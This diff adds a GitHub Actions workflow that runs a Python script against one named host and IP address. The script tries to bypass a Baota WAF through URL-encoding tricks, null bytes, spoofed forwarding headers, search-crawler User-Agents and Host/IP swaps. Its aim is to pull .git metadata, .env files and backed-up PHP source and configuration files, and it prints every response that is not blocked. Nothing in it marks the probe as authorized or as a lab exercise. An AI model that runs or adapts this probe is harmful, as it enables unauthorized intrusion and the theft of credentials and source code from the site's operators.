@@ -1,0 +1,59 @@
+name: wafbypass
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - name: Baota WAF 9.8.4 source and git bypass matrix
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,concurrent.futures,itertools
+          urllib3.disable_warnings()
+          IP='134.122.128.29'
+          targets=[
+            '/.git/HEAD','/.git/config','/.git/index','/.env','/.env.bak',
+            '/private/Eaod85401.php.bak','/api/EaodLogin.php.bak','/private/auth_check.php.bak','/api/auth_check.php.bak',
+            '/private/Eaod45071.php.bak','/private/createacc.php.bak','/config/config.php.bak'
+          ]
+          paths=[]
+          for t in targets:
+            paths += [t,t+'?x=1',t.replace('.', '%2e',1),t.replace('.', '%2E',1)]
+            if t.endswith('.bak'):
+              root=t[:-4]; paths += [root+'.b%61k',root+'.ba%6b',root+'.%62ak',root+'.b%61%6b',root+'%2ebak',root+'.bak%3f',root+'.bak/.',root+'.bak%00']
+            if '.git' in t:
+              paths += [t.replace('.git','.%67it'),t.replace('.git','%2egit'),t.replace('/','%2f'),t.replace('/', '//',1),t+'/',t+'%3f']
+          paths=list(dict.fromkeys(paths))
+          headersets=[
+            ('plain',{}),
+            ('xff-local',{'X-Forwarded-For':'127.0.0.1','X-Real-IP':'127.0.0.1'}),
+            ('xff-self',{'X-Forwarded-For':IP,'X-Real-IP':IP}),
+            ('google',{'User-Agent':'Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)'}),
+            ('baidu',{'User-Agent':'Mozilla/5.0 (compatible; Baiduspider/2.0; +http://www.baidu.com/search/spider.html)'}),
+            ('ajax',{'X-Requested-With':'XMLHttpRequest','Referer':'https://wss.aipopo.click/'}),
+            ('origin',{'X-Forwarded-Host':'localhost','X-Original-URL': '/private/Eaod85401.php.bak'}),
+          ]
+          tests=[]
+          # Full header variants on key paths, path encodings with plain headers
+          for hs in headersets:
+            for p in targets: tests.append(('https',hs[0],'wss.aipopo.click',p,hs[1],'get'))
+          for p in paths:
+            tests.append(('https','plain','wss.aipopo.click',p,{},'get'))
+          for p in ['/.git/HEAD','/.git/config','/private/Eaod85401.php.bak','/api/EaodLogin.php.bak']:
+            tests += [('https','host-ip','wss.aipopo.click',p,{},'get'),('http','host','wss.aipopo.click',p,{},'get'),('http','snihost','wss.aipopo.click',p,{},'get')]
+            for m in ['head','post','options']: tests.append(('https','plain','wss.aipopo.click',p,{},m))
+          def one(t):
+            proto,mode,host,p,extra,meth=t
+            try:
+              if mode=='host-ip': url=f'https://{IP}{p}'; hdr={'User-Agent':'Mozilla/5.0','Host':host,**extra}; verify=False
+              elif mode=='host': url=f'http://{IP}{p}'; hdr={'User-Agent':'Mozilla/5.0','Host':host,**extra}; verify=True
+              elif mode=='snihost': url=f'http://{IP}{p}'; hdr={'User-Agent':'Mozilla/5.0','Host':host,**extra}; verify=True
+              else: url=f'{proto}://{host}{p}'; hdr={'User-Agent':'Mozilla/5.0',**extra}; verify=False
+              r=getattr(requests,meth)(url,headers=hdr,timeout=12,verify=verify,allow_redirects=False)
+              if r.status_code not in (403,404): return (t,r.status_code,len(r.content),r.headers.get('content-type'),r.headers.get('location'),r.text[:1200])
+            except Exception as e: return (t,'ERR',0,'','',repr(e))
+            return None
+          with concurrent.futures.ThreadPoolExecutor(max_workers=12) as ex:
+            for x in ex.map(one,tests):
+              if x: print('WAF',x,flush=True)
+          PY
